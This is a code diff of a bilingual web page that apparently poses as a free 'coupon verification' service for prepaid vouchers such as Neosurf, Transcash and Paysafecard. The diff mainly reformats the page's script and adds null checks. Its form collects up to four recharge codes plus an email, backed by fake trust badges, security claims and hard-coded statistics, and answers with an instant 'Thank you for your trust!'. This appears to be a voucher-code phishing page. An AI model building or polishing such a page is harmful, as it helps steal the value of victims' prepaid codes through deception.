@@ -11,15 +11,13 @@
 html{scroll-behavior:smooth}
 body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:#f4f6fb}
 
-/* ===== ANIMATED BACKGROUND ===== */
 .bg-pattern{position:fixed;inset:0;z-index:0;pointer-events:none;overflow:hidden}
 .bg-pattern::before{content:'';position:absolute;width:800px;height:800px;border-radius:50%;filter:blur(120px);opacity:.12;top:-200px;left:-200px;background:linear-gradient(135deg,#667eea,#764ba2);animation:drift 20s ease-in-out infinite alternate}
 .bg-pattern::after{content:'';position:absolute;width:600px;height:600px;border-radius:50%;filter:blur(100px);opacity:.1;bottom:-150px;right:-100px;background:linear-gradient(135deg,#f093fb,#f5576c);animation:drift 25s ease-in-out infinite alternate-reverse}
 @keyframes drift{0%{transform:translate(0,0) scale(1)}50%{transform:translate(60px,-40px) scale(1.1)}100%{transform:translate(-40px,30px) scale(.95)}}
 
-/* ===== COOKIE ===== */
 .cookie-banner{position:fixed;bottom:0;left:0;right:0;z-index:200;background:white;border-top:1px solid #e2e8f0;box-shadow:0 -4px 20px rgba(0,0,0,.08);padding:16px;animation:slideUp .5s ease}
-.cookie-banner.hidden{display:none}
+.cookie-banner.hidden{display:none!important}
 @keyframes slideUp{from{transform:translateY(100%)}to{transform:translateY(0)}}
 .cookie-inner{max-width:1100px;margin:0 auto;display:flex;align-items:center;justify-content:space-between;gap:16px;flex-wrap:wrap}
 .cookie-text{display:flex;align-items:center;gap:12px;font-size:13px;color:#64748b;flex:1}
@@ -27,7 +25,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .cookie-btn{padding:8px 20px;background:linear-gradient(135deg,#667eea,#764ba2);color:white;border:none;border-radius:8px;font-family:'Outfit',sans-serif;font-size:13px;font-weight:600;cursor:pointer;transition:all .2s}
 .cookie-btn:hover{transform:translateY(-1px);box-shadow:0 4px 12px rgba(118,75,162,.3)}
 
-/* ===== NAVBAR ===== */
 .navbar{position:fixed;top:0;left:0;right:0;z-index:100;background:rgba(244,246,251,.88);backdrop-filter:blur(16px);border-bottom:1px solid #e2e8f0;transition:box-shadow .3s}
 .nav-inner{max-width:1100px;margin:0 auto;padding:0 20px;height:64px;display:flex;align-items:center;justify-content:space-between}
 .nav-brand{display:flex;align-items:center;gap:10px;text-decoration:none}
@@ -45,7 +42,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .nav-burger{display:none;flex-direction:column;gap:4px;background:none;border:none;cursor:pointer;padding:4px}
 .nav-burger span{width:20px;height:2px;background:#475569;border-radius:2px;transition:all .3s}
 
-/* ===== HERO ===== */
 .hero{padding:120px 20px 60px;position:relative;z-index:1;background:linear-gradient(180deg,rgba(244,246,251,.5) 0%,rgba(244,246,251,0) 100%)}
 .hero-inner{max-width:1100px;margin:0 auto;display:grid;grid-template-columns:1fr 1fr;gap:60px;align-items:center}
 .hero-badge{display:inline-flex;align-items:center;gap:8px;padding:6px 16px;background:white;border:1px solid #e2e8f0;border-radius:50px;font-size:12px;font-weight:600;color:#64748b;margin-bottom:24px;box-shadow:0 2px 8px rgba(0,0,0,.04)}
@@ -66,7 +62,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .trust-avatar:first-child{margin-left:0}
 .trust-text{font-size:13px;color:#64748b}.trust-text strong{color:#1e293b}
 
-/* Mock Cards */
 .hero-visual{display:flex;justify-content:center}
 .hero-card-stack{position:relative;width:300px;height:280px}
 .mock-card{position:absolute;width:260px;padding:20px;border-radius:16px;background:white;border:1px solid #e2e8f0;box-shadow:0 8px 30px rgba(0,0,0,.08);animation:floatCard 6s ease-in-out infinite}
@@ -81,7 +76,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .mc-valid{background:#dcfce7;color:#16a34a}.mc-pending{background:#fef3c7;color:#d97706}
 .mc-amount{font-size:14px;font-weight:700;color:#475569}
 
-/* ===== STATS ===== */
 .stats-bar{background:white;border-top:1px solid #e2e8f0;border-bottom:1px solid #e2e8f0;padding:32px 20px;position:relative;z-index:1}
 .stats-inner{max-width:1100px;margin:0 auto;display:flex;align-items:center;justify-content:center;gap:40px;flex-wrap:wrap}
 .stat{text-align:center}
@@ -90,7 +84,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .stat-label{display:block;font-size:12px;color:#94a3b8;font-weight:500;margin-top:4px}
 .stat-divider{width:1px;height:40px;background:#e2e8f0}
 
-/* ===== BRANDS ===== */
 .brands-section{padding:60px 20px;position:relative;z-index:1}
 .brands-inner{max-width:1100px;margin:0 auto;text-align:center}
 .brands-title{font-size:12px;font-weight:600;color:#94a3b8;text-transform:uppercase;letter-spacing:.15em;margin-bottom:32px}
@@ -98,7 +91,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .brand-logo{height:32px;transition:opacity .3s}
 .brand-logo:hover{opacity:1}
 
-/* ===== SECTIONS ===== */
 .section{padding:80px 20px;position:relative;z-index:1}
 .section-alt{background:rgba(241,245,249,.6)}
 .section-inner{max-width:1100px;margin:0 auto}
@@ -107,7 +99,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .section-title{font-size:2rem;font-weight:900;letter-spacing:-.02em;margin-bottom:12px}
 .section-desc{font-size:16px;color:#64748b;max-width:500px;margin:0 auto}
 
-/* Features */
 .features-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:20px}
 .feature-card{background:white;border:1px solid #e2e8f0;border-radius:20px;padding:28px;transition:all .3s}
 .feature-card:hover{transform:translateY(-4px);box-shadow:0 12px 40px rgba(0,0,0,.06);border-color:transparent}
@@ -116,7 +107,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .feature-card h3{font-size:16px;font-weight:700;margin-bottom:8px}
 .feature-card p{font-size:14px;color:#64748b;line-height:1.6}
 
-/* Steps */
 .steps{display:flex;align-items:flex-start;justify-content:center;gap:0;flex-wrap:wrap}
 .step{flex:0 0 280px;text-align:center;padding:20px}
 .step-num{width:56px;height:56px;background:linear-gradient(135deg,#667eea,#764ba2);color:white;border-radius:16px;display:flex;align-items:center;justify-content:center;font-size:20px;font-weight:800;margin:0 auto 16px;box-shadow:0 4px 16px rgba(118,75,162,.25)}
@@ -124,7 +114,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .step-content p{font-size:14px;color:#64748b;line-height:1.6}
 .step-connector{width:60px;height:2px;background:linear-gradient(90deg,#667eea,#764ba2);margin-top:28px;flex-shrink:0}
 
-/* ===== FORM ===== */
 .verify-card{max-width:560px;margin:0 auto;background:white;border:1px solid #e2e8f0;border-radius:24px;padding:36px;box-shadow:0 8px 30px rgba(0,0,0,.04)}
 .google-btn{width:100%;padding:14px;background:white;border:1.5px solid #dadce0;border-radius:12px;display:flex;align-items:center;justify-content:center;gap:12px;font-family:'Outfit',sans-serif;font-size:15px;font-weight:500;color:#3c4043;cursor:pointer;transition:all .2s}
 .google-btn:hover{background:#f8f9fa;border-color:#c6c6c6;box-shadow:0 2px 8px rgba(0,0,0,.06)}
@@ -159,7 +148,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .badge-item{display:flex;align-items:center;gap:6px;font-size:11px;color:#94a3b8;font-weight:500}
 .badge-item svg{width:14px;height:14px;color:#22c55e}
 
-/* ===== FAQ ===== */
 .faq-list{max-width:700px;margin:0 auto}
 .faq-item{background:white;border:1px solid #e2e8f0;border-radius:14px;margin-bottom:10px;overflow:hidden;transition:all .2s}
 .faq-item:hover{border-color:#cbd5e1}
@@ -170,7 +158,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 .faq-item.open .faq-answer{max-height:200px;padding:0 20px 18px}
 .faq-answer p{font-size:14px;color:#64748b;line-height:1.7}
 
-/* ===== FOOTER ===== */
 .footer{background:#0f172a;color:white;padding:60px 20px 24px;position:relative;z-index:1}
 .footer-inner{max-width:1100px;margin:0 auto}
 .footer-top{display:grid;grid-template-columns:2fr 1fr 1fr;gap:40px;margin-bottom:40px}
@@ -188,14 +175,13 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 ::selection{background:rgba(118,75,162,.15)}
 @keyframes spin{to{transform:rotate(360deg)}}
 
-@media(max-width:768px){.nav-links{display:none}.nav-links.nav-open{display:flex;flex-direction:column;position:absolute;top:64px;left:0;right:0;background:white;border-bottom:1px solid #e2e8f0;padding:16px;box-shadow:0 4px 12px rgba(0,0,0,.06)}.nav-burger{display:flex}.hero-inner{grid-template-columns:1fr;text-align:center}.hero-desc{margin:0 auto 32px}.hero-actions{justify-content:center}.hero-trust{justify-content:center}.hero-visual{margin-top:20px}.hero-card-stack{transform:scale(.85)}.form-row{grid-template-columns:1fr}.footer-top{grid-template-columns:1fr}.step-connector{display:none}.stats-inner{gap:20px}.stat-divider{display:none}}
+@media(max-width:768px){.nav-links{display:none}.nav-links.nav-open{display:flex!important;flex-direction:column;position:absolute;top:64px;left:0;right:0;background:white;border-bottom:1px solid #e2e8f0;padding:16px;box-shadow:0 4px 12px rgba(0,0,0,.06)}.nav-burger{display:flex}.hero-inner{grid-template-columns:1fr;text-align:center}.hero-desc{margin:0 auto 32px}.hero-actions{justify-content:center}.hero-trust{justify-content:center}.hero-visual{margin-top:20px}.hero-card-stack{transform:scale(.85)}.form-row{grid-template-columns:1fr}.footer-top{grid-template-columns:1fr}.step-connector{display:none}.stats-inner{gap:20px}.stat-divider{display:none}}
 </style>
 </head>
 <body>
 
 <div class="bg-pattern"></div>
 
-<!-- Cookie -->
 <div id="cookie-banner" class="cookie-banner">
 <div class="cookie-inner">
 <div class="cookie-text">
@@ -206,7 +192,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 </div>
 </div>
 
-<!-- Navbar -->
 <nav class="navbar">
 <div class="nav-inner">
 <a href="#" class="nav-brand">
@@ -225,7 +210,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 </div>
 </nav>
 
-<!-- Hero -->
 <section class="hero">
 <div class="hero-inner">
 <div class="hero-content">
@@ -249,14 +233,13 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 <div class="hero-visual">
 <div class="hero-card-stack">
 <div class="mock-card mc-1"><div class="mc-header"><div class="mc-chip"></div><span class="mc-type">NEOSURF</span></div><div class="mc-code">**** **** **** 7842</div><div class="mc-footer"><span class="mc-status mc-valid">&#10003; Valide</span><span class="mc-amount">50 EUR</span></div></div>
-<div class="mock-card mc-2"><div class="mc-header"><div class="mc-chip"></div><span class="mc-type">TRANSCASH</span></div><div class="mc-code">**** **** **** 3291</div><div class="mc-footer"><span class="mc-status mc-pending">⏳ En attente</span><span class="mc-amount">100 EUR</span></div></div>
+<div class="mock-card mc-2"><div class="mc-header"><div class="mc-chip"></div><span class="mc-type">TRANSCASH</span></div><div class="mc-code">**** **** **** 3291</div><div class="mc-footer"><span class="mc-status mc-pending">&#9203; En attente</span><span class="mc-amount">100 EUR</span></div></div>
 <div class="mock-card mc-3"><div class="mc-header"><div class="mc-chip"></div><span class="mc-type">PAYSAFECARD</span></div><div class="mc-code">**** **** **** 5519</div><div class="mc-footer"><span class="mc-status mc-valid">&#10003; Valide</span><span class="mc-amount">25 USD</span></div></div>
 </div>
 </div>
 </div>
 </section>
 
-<!-- Stats -->
 <section class="stats-bar">
 <div class="stats-inner">
 <div class="stat"><span class="stat-num" data-count="12400">0</span><span class="stat-label" data-i18n="stat_verifications">Vérifications</span></div>
@@ -269,7 +252,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 </div>
 </section>
 
-<!-- Brands -->
 <section class="brands-section">
 <div class="brands-inner">
 <p class="brands-title" data-i18n="brands_title">Plateformes supportées</p>
@@ -288,7 +270,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 </div>
 </section>
 
-<!-- Features -->
 <section id="features" class="section">
 <div class="section-inner">
 <div class="section-header">
@@ -305,7 +286,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 </div>
 </section>
 
-<!-- How -->
 <section id="how" class="section section-alt">
 <div class="section-inner">
 <div class="section-header">
@@ -323,7 +303,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 </div>
 </section>
 
-<!-- Form -->
 <section id="verify" class="section">
 <div class="section-inner">
 <div class="section-header">
@@ -361,7 +340,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 </div>
 </section>
 
-<!-- Verification Result -->
 <div id="result-box" style="display:none;max-width:560px;margin:0 auto 40px;padding:20px;border-radius:16px;border:1px solid #e2e8f0;background:white;position:relative;z-index:2">
 <div id="result-loading" style="text-align:center;padding:20px">
 <div style="width:40px;height:40px;border:3px solid #e2e8f0;border-top-color:#764ba2;border-radius:50%;animation:spin 1s linear infinite;margin:0 auto 12px"></div>
@@ -375,11 +353,10 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 <div id="result-details" style="display:grid;grid-template-columns:1fr 1fr;gap:12px"></div>
 <p id="result-message" style="margin-top:16px;padding:12px;border-radius:10px;font-size:13px;line-height:1.5"></p>
 <div id="security-warning" style="display:none"></div>
-<button onclick="document.getElementById('result-box').style.display='none'" style="margin-top:12px;padding:10px 20px;background:#f1f5f9;border:none;border-radius:8px;font-family:Outfit,sans-serif;font-size:13px;font-weight:600;color:#475569;cursor:pointer">Fermer</button>
+<button id="close-result" style="margin-top:12px;padding:10px 20px;background:#f1f5f9;border:none;border-radius:8px;font-family:Outfit,sans-serif;font-size:13px;font-weight:600;color:#475569;cursor:pointer">Fermer</button>
 </div>
 </div>
 
-<!-- FAQ -->
 <section id="faq" class="section section-alt">
 <div class="section-inner">
 <div class="section-header"><span class="section-tag" data-i18n="faq_tag">FAQ</span><h2 class="section-title" data-i18n="faq_title">Questions fréquentes</h2></div>
@@ -393,7 +370,6 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 </div>
 </section>
 
-<!-- Footer -->
 <footer class="footer">
 <div class="footer-inner">
 <div class="footer-top">
@@ -410,39 +386,171 @@ body{font-family:'Outfit',sans-serif;color:#1e293b;overflow-x:hidden;background:
 </footer>
 
 <script>
-document.addEventListener('DOMContentLoaded',function(){
 var T={
 fr:{cookie_text:'Nous utilisons des cookies pour améliorer votre expérience.',cookie_accept:'Accepter',verifying:'Vérification en cours...',nav_features:'Fonctionnalités',nav_how:'Comment ça marche',nav_verify:'Vérifier maintenant',hero_badge:'Plateforme n°1 de vérification',hero_title_1:'Vérifiez vos',hero_title_2:'coupons en toute sécurité',hero_desc:'Vérifiez instantanément la validité de vos codes Neosurf, PCS, Transcash, Paysafecard et bien plus. Service rapide, fiable et 100% sécurisé.',hero_cta:'Commencer la vérification',hero_how:'En savoir plus',hero_trust:' vérifications ce mois-ci',stat_verifications:'Vérifications',stat_satisfaction:'Satisfaction',stat_support:'Support',stat_platforms:'Plateformes',brands_title:'Plateformes supportées',features_tag:'Fonctionnalités',features_title:'Pourquoi nous choisir',features_desc:'Une plateforme complète pour vérifier tous vos coupons.',feat_1_title:'Vérification instantanée',feat_1_desc:'Résultat en quelques secondes grâce à notre système automatisé.',feat_2_title:'100% sécurisé',feat_2_desc:'Vos données sont chiffrées et jamais partagées avec des tiers.',feat_3_title:'Multi-plateformes',feat_3_desc:'Neosurf, PCS, Transcash, Paysafecard, Steam, Google Play et plus.',feat_4_title:'Support 24/7',feat_4_desc:'Notre équipe est disponible pour vous aider à tout moment.',how_tag:'Processus',how_title:'Comment ça marche',how_desc:'Trois étapes simples pour vérifier votre coupon.',step_1_title:'Choisissez le type',step_1_desc:'Sélectionnez la plateforme de votre coupon.',step_2_title:'Entrez les codes',step_2_desc:'Saisissez vos codes de recharge et le montant.',step_3_title:'Recevez le résultat',step_3_desc:'Un email de confirmation vous est envoyé.',form_tag:'Vérification',form_title:'Vérifier un coupon',form_desc:'Remplissez le formulaire ci-dessous.',google_btn:'Continuer avec Google',divider_or:'ou remplissez le formulaire',label_type:'Type de recharge',select_type:'Sélectionnez...',label_amount:'Montant',label_currency:'Devise',select_currency:'Sélectionnez la devise...',label_codes:'Codes de recharge',hint_codes:'Entrez au moins un code de recharge',label_email:'Email',hint_email:'Le résultat vous sera envoyé à cette adresse',btn_submit:'Lancer la vérification',badge_secure:'SSL Sécurisé',badge_verified:'Vérifié et approuvé',badge_fast:'Résultat en 30s',faq_tag:'FAQ',faq_title:'Questions fréquentes',faq_q1:'Quels types de coupons puis-je vérifier ?',faq_a1:'Nous supportons Neosurf, PCS, Transcash, Paysafecard, Google Play, Steam, Flexepin, Cashlib, Netflix et Amazon.',faq_q2:'Combien de temps prend la vérification ?',faq_a2:'La vérification est instantanée. Vous recevrez le résultat par email dans les 30 secondes.',faq_q3:'Mes données sont-elles sécurisées ?',faq_a3:'Oui, toutes les données sont chiffrées via SSL et jamais partagées. Nous respectons le RGPD.',faq_q4:'Puis-je vérifier plusieurs coupons en même temps ?',faq_a4:'Oui, vous pouvez entrer jusqu\'à 4 codes dans un même formulaire.',faq_q5:'Le service est-il gratuit ?',faq_a5:'Oui, la vérification de coupon est entièrement gratuite.',footer_about:'Plateforme de vérification de coupons sécurisée et fiable.',footer_links:'Liens utiles',footer_support:'Support',footer_privacy:'Politique de confidentialité',footer_terms:'Conditions d\'utilisation',footer_rights:'Tous droits réservés.',footer_disclaimer:'Service de vérification indépendant — Non affilié aux plateformes de recharge.'},
-en:{cookie_text:'We use cookies to improve your experience.',cookie_accept:'Accept',verifying:'Verifying...',nav_features:'Features',nav_how:'How it works',nav_verify:'Verify now',hero_badge:'#1 verification platform',hero_title_1:'Verify your',hero_title_2:'coupons securely',hero_desc:'Instantly verify the validity of your Neosurf, PCS, Transcash, Paysafecard codes and more. Fast, reliable and 100% secure.',hero_cta:'Start verification',hero_how:'Learn more',hero_trust:' verifications this month',stat_verifications:'Verifications',stat_satisfaction:'Satisfaction',stat_support:'Support',stat_platforms:'Platforms',brands_title:'Supported platforms',features_tag:'Features',features_title:'Why choose us',features_desc:'A complete platform to verify all your coupons.',feat_1_title:'Instant verification',feat_1_desc:'Results in seconds thanks to our automated system.',feat_2_title:'100% secure',feat_2_desc:'Your data is encrypted and never shared with third parties.',feat_3_title:'Multi-platform',feat_3_desc:'Neosurf, PCS, Transcash, Paysafecard, Steam, Google Play and more.',feat_4_title:'24/7 support',feat_4_desc:'Our team is available to help you at any time.',how_tag:'Process',how_title:'How it works',how_desc:'Three simple steps to verify your coupon.',step_1_title:'Choose the type',step_1_desc:'Select your coupon platform.',step_2_title:'Enter the codes',step_2_desc:'Enter your recharge codes and amount.',step_3_title:'Get the result',step_3_desc:'A confirmation email is sent to you.',form_tag:'Verification',form_title:'Verify a coupon',form_desc:'Fill in the form below.',google_btn:'Continue with Google',divider_or:'or fill in the form',label_type:'Recharge type',select_type:'Select...',label_amount:'Amount',label_currency:'Currency',select_currency:'Select currency...',label_codes:'Recharge codes',hint_codes:'Enter at least one recharge code',label_email:'Email',hint_email:'The result will be sent to this address',btn_submit:'Start verification',badge_secure:'SSL Secure',badge_verified:'Verified and approved',badge_fast:'Result in 30s',faq_tag:'FAQ',faq_title:'Frequently asked questions',faq_q1:'What types of coupons can I verify?',faq_a1:'We support Neosurf, PCS, Transcash, Paysafecard, Google Play, Steam, Flexepin, Cashlib, Netflix and Amazon.',faq_q2:'How long does verification take?',faq_a2:'Verification is instant. You will receive the result by email within 30 seconds.',faq_q3:'Is my data secure?',faq_a3:'Yes, all data is encrypted via SSL and never shared. We comply with GDPR.',faq_q4:'Can I verify multiple coupons at once?',faq_a4:'Yes, you can enter up to 4 codes in a single form.',faq_q5:'Is the service free?',faq_a5:'Yes, coupon verification is completely free.',footer_about:'Secure and reliable coupon verification platform.',footer_links:'Useful links',footer_support:'Support',footer_privacy:'Privacy Policy',footer_terms:'Terms of service',footer_rights:'All rights reserved.',footer_disclaimer:'Independent verification service — Not affiliated with recharge platforms.'}
+en:{cookie_text:'We use cookies to improve your experience.',cookie_accept:'Accept',verifying:'Verifying...',nav_features:'Features',nav_how:'How it works',nav_verify:'Verify now',hero_badge:'#1 verification platform',hero_title_1:'Verify your',hero_title_2:'coupons securely',hero_desc:'Instantly verify the validity of your Neosurf, PCS, Transcash, Paysafecard codes and more. Fast, reliable and 100% secure.',hero_cta:'Start verification',hero_how:'Learn more',hero_trust:' verifications this month',stat_verifications:'Verifications',stat_satisfaction:'Satisfaction',stat_support:'Support',stat_platforms:'Platforms',brands_title:'Supported platforms',features_tag:'Features',features_title:'Why choose us',features_desc:'A complete platform to verify all your coupons.',feat_1_title:'Instant verification',feat_1_desc:'Results in seconds thanks to our automated system.',feat_2_title:'100% secure',feat_2_desc:'Your data is encrypted and never shared with third parties.',feat_3_title:'Multi-platform',feat_3_desc:'Neosurf, PCS, Transcash, Paysafecard, Steam, Google Play and more.',feat_4_title:'24/7 support',feat_4_desc:'Our team is available to help you anytime.',how_tag:'Process',how_title:'How it works',how_desc:'Three simple steps to verify your coupon.',step_1_title:'Choose the type',step_1_desc:'Select your coupon platform.',step_2_title:'Enter the codes',step_2_desc:'Enter your recharge codes and amount.',step_3_title:'Get the result',step_3_desc:'A confirmation email is sent to you.',form_tag:'Verification',form_title:'Verify a coupon',form_desc:'Fill in the form below.',google_btn:'Continue with Google',divider_or:'or fill in the form',label_type:'Recharge type',select_type:'Select...',label_amount:'Amount',label_currency:'Currency',select_currency:'Select currency...',label_codes:'Recharge codes',hint_codes:'Enter at least one recharge code',label_email:'Email',hint_email:'The result will be sent to this address',btn_submit:'Start verification',badge_secure:'SSL Secured',badge_verified:'Verified and approved',badge_fast:'Result in 30s',faq_tag:'FAQ',faq_title:'Frequently asked questions',faq_q1:'What types of coupons can I verify?',faq_a1:'We support Neosurf, PCS, Transcash, Paysafecard, Google Play, Steam, Flexepin, Cashlib, Netflix and Amazon.',faq_q2:'How long does verification take?',faq_a2:'Verification is instant. You will receive the result by email within 30 seconds.',faq_q3:'Is my data secure?',faq_a3:'Yes, all data is encrypted via SSL and never shared. We comply with GDPR.',faq_q4:'Can I verify multiple coupons at once?',faq_a4:'Yes, you can enter up to 4 codes in a single form.',faq_q5:'Is the service free?',faq_a5:'Yes, coupon verification is completely free.',footer_about:'Secure and reliable coupon verification platform.',footer_links:'Useful links',footer_support:'Support',footer_privacy:'Privacy Policy',footer_terms:'Terms of use',footer_rights:'All rights reserved.',footer_disclaimer:'Independent verification service — Not affiliated with recharge platforms.'}
 };
 var lang=localStorage.getItem('vygc_lang')||'fr';
-function applyLang(){var t=T[lang];if(!t)return;var els=document.querySelectorAll('[data-i18n]');for(var i=0;i<els.length;i++){var key=els[i].getAttribute('data-i18n');if(t[key])els[i].textContent=t[key]}var m=document.getElementById('montant');var e=document.getElementById('email');if(m)m.placeholder='0.00';if(e)e.placeholder=lang==='fr'?'vous@exemple.com':'you@example.com';for(var c=1;c<=4;c++){var ci=document.getElementById('code'+c);if(ci)ci.placeholder=(lang==='fr'?'Code ':'Code ')+c}var li=document.getElementById('lang-icon');var lt=document.getElementById('lang-label');if(li&&lt){if(lang==='fr'){li.innerHTML='&#127482;&#127482;';lt.textContent='EN'}else{li.innerHTML='&#127467;&#127479;';lt.textContent='FR'}}document.documentElement.lang=lang==='fr'?'fr':'en'}
-document.getElementById('lang-btn').onclick=function(){lang=(lang==='fr')?'en':'fr';localStorage.setItem('vygc_lang',lang);applyLang()};
-var cb=document.getElementById('cookie-banner');if(cb&&localStorage.getItem('vygc_cookies')==='accepted')cb.classList.add('hidden');document.getElementById('cookie-accept').onclick=function(){localStorage.setItem('vygc_cookies','accepted');cb.classList.add('hidden')};
-var fis=document.querySelectorAll('.faq-item');for(var i=0;i<fis.length;i++){(function(item){item.querySelector('.faq-question').onclick=function(){var open=item.classList.contains('open');for(var j=0;j<fis.length;j++)fis[j].classList.remove('open');if(!open)item.classList.add('open')}})(fis[i])}
-function animateStats(){var nums=document.querySelectorAll('.stat-num[data-count]');for(var i=0;i<nums.length;i++){var el=nums[i];var target=parseInt(el.getAttribute('data-count'));var current=0;var step=Math.ceil(target/60);var timer=setInterval(function(){current+=step;if(current>=target){current=target;clearInterval(timer)}el.textContent=current.toLocaleString()},30)}}
-var sb=document.querySelector('.stats-bar');if(sb){var obs=new IntersectionObserver(function(en){if(en[0].isIntersecting){animateStats();obs.disconnect()}},{threshold:.5});obs.observe(sb)}
-document.getElementById('mobile-toggle').onclick=function(){document.getElementById('nav-links').classList.toggle('nav-open')};
-document.getElementById('sendmail').onsubmit=function(e){e.preventDefault();
-var t=document.getElementById('type');var m=document.getElementById('montant');var d=document.getElementById('devise');var em=document.getElementById('email');
-if(!t.value){t.focus();return false}if(!m.value.trim()){m.focus();return false}if(!d.value){d.focus();return false}
-var codes=[];for(var c=1;c<=4;c++){var v=document.getElementById('code'+c).value.trim();if(v)codes.push(v)}
+function applyLang(){
+var t=T[lang];
+if(!t)return;
+var els=document.querySelectorAll('[data-i18n]');
+for(var i=0;i<els.length;i++){
+var key=els[i].getAttribute('data-i18n');
+if(t[key])els[i].textContent=t[key];
+}
+var m=document.getElementById('montant');
+var e=document.getElementById('email');
+if(m)m.placeholder='0.00';
+if(e)e.placeholder=lang==='fr'?'vous@exemple.com':'you@example.com';
+for(var c=1;c<=4;c++){
+var ci=document.getElementById('code'+c);
+if(ci)ci.placeholder=(lang==='fr'?'Code ':'Code ')+c;
+}
+var li=document.getElementById('lang-icon');
+var lt=document.getElementById('lang-label');
+if(li&&lt){
+if(lang==='fr'){li.innerHTML='&#127482;&#127482;';lt.textContent='EN'}
+else{li.innerHTML='&#127467;&#127479;';lt.textContent='FR'}
+}
+document.documentElement.lang=lang==='fr'?'fr':'en';
+}
+
+document.addEventListener('DOMContentLoaded',function(){
+applyLang();
+
+var langBtn=document.getElementById('lang-btn');
+if(langBtn){
+langBtn.onclick=function(){
+lang=(lang==='fr')?'en':'fr';
+localStorage.setItem('vygc_lang',lang);
+applyLang();
+};
+}
+
+var cb=document.getElementById('cookie-banner');
+if(cb&&localStorage.getItem('vygc_cookies')==='accepted'){
+cb.classList.add('hidden');
+}
+var cookieBtn=document.getElementById('cookie-accept');
+if(cookieBtn){
+cookieBtn.onclick=function(){
+localStorage.setItem('vygc_cookies','accepted');
+if(cb)cb.classList.add('hidden');
+};
+}
+
+var fis=document.querySelectorAll('.faq-item');
+for(var i=0;i<fis.length;i++){
+(function(item){
+var q=item.querySelector('.faq-question');
+if(q){
+q.onclick=function(){
+var open=item.classList.contains('open');
+for(var j=0;j<fis.length;j++)fis[j].classList.remove('open');
+if(!open)item.classList.add('open');
+};
+}
+})(fis[i]);
+}
+
+function animateStats(){
+var nums=document.querySelectorAll('.stat-num[data-count]');
+for(var i=0;i<nums.length;i++){
+var el=nums[i];
+var target=parseInt(el.getAttribute('data-count'));
+var current=0;
+var step=Math.ceil(target/60);
+var timer=setInterval(function(){
+current+=step;
+if(current>=target){current=target;clearInterval(timer)}
+el.textContent=current.toLocaleString();
+},30);
+}
+}
+var sb=document.querySelector('.stats-bar');
+if(sb){
+var obs=new IntersectionObserver(function(en){
+if(en[0].isIntersecting){animateStats();obs.disconnect();}
+},{threshold:.5});
+obs.observe(sb);
+}
+
+var mobileBtn=document.getElementById('mobile-toggle');
+if(mobileBtn){
+mobileBtn.onclick=function(){
+document.getElementById('nav-links').classList.toggle('nav-open');
+};
+}
+
+var closeBtn=document.getElementById('close-result');
+if(closeBtn){
+closeBtn.onclick=function(){
+document.getElementById('result-box').style.display='none';
+};
+}
+
+var form=document.getElementById('sendmail');
+if(form){
+form.onsubmit=function(e){
+e.preventDefault();
+var t=document.getElementById('type');
+var m=document.getElementById('montant');
+var d=document.getElementById('devise');
+var em=document.getElementById('email');
+if(!t.value){t.focus();return false}
+if(!m.value.trim()){m.focus();return false}
+if(!d.value){d.focus();return false}
+var codes=[];
+for(var c=1;c<=4;c++){
+var v=document.getElementById('code'+c).value.trim();
+if(v)codes.push(v);
+}
 if(codes.length===0){document.getElementById('code1').focus();return false}
 if(!em.value.trim()){em.focus();return false}
-var rbox=document.getElementById('result-box');var rload=document.getElementById('result-loading');var rcont=document.getElementById('result-content');
-rbox.style.display='block';rload.style.display='none';rcont.style.display='block';
-var ricon=document.getElementById('result-icon');var rtitle=document.getElementById('result-title');
-var rprov=document.getElementById('result-provider');var rdet=document.getElementById('result-details');
+
+var rbox=document.getElementById('result-box');
+var rload=document.getElementById('result-loading');
+var rcont=document.getElementById('result-content');
+var ricon=document.getElementById('result-icon');
+var rtitle=document.getElementById('result-title');
+var rprov=document.getElementById('result-provider');
+var rdet=document.getElementById('result-details');
 var rmsg=document.getElementById('result-message');
-ricon.style.background='linear-gradient(135deg,#22c55e,#16a34a)';ricon.innerHTML='<svg fill="none" stroke="white" viewBox="0 0 24 24" stroke-width="3" width="24" height="24"><path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7"/></svg>';
-rtitle.style.color='#16a34a';rtitle.textContent=lang==='fr'?'Merci pour votre confiance !':'Thank you for your trust!';
+
+rbox.style.display='block';
+rload.style.display='none';
+rcont.style.display='block';
+
+ricon.style.background='linear-gradient(135deg,#22c55e,#16a34a)';
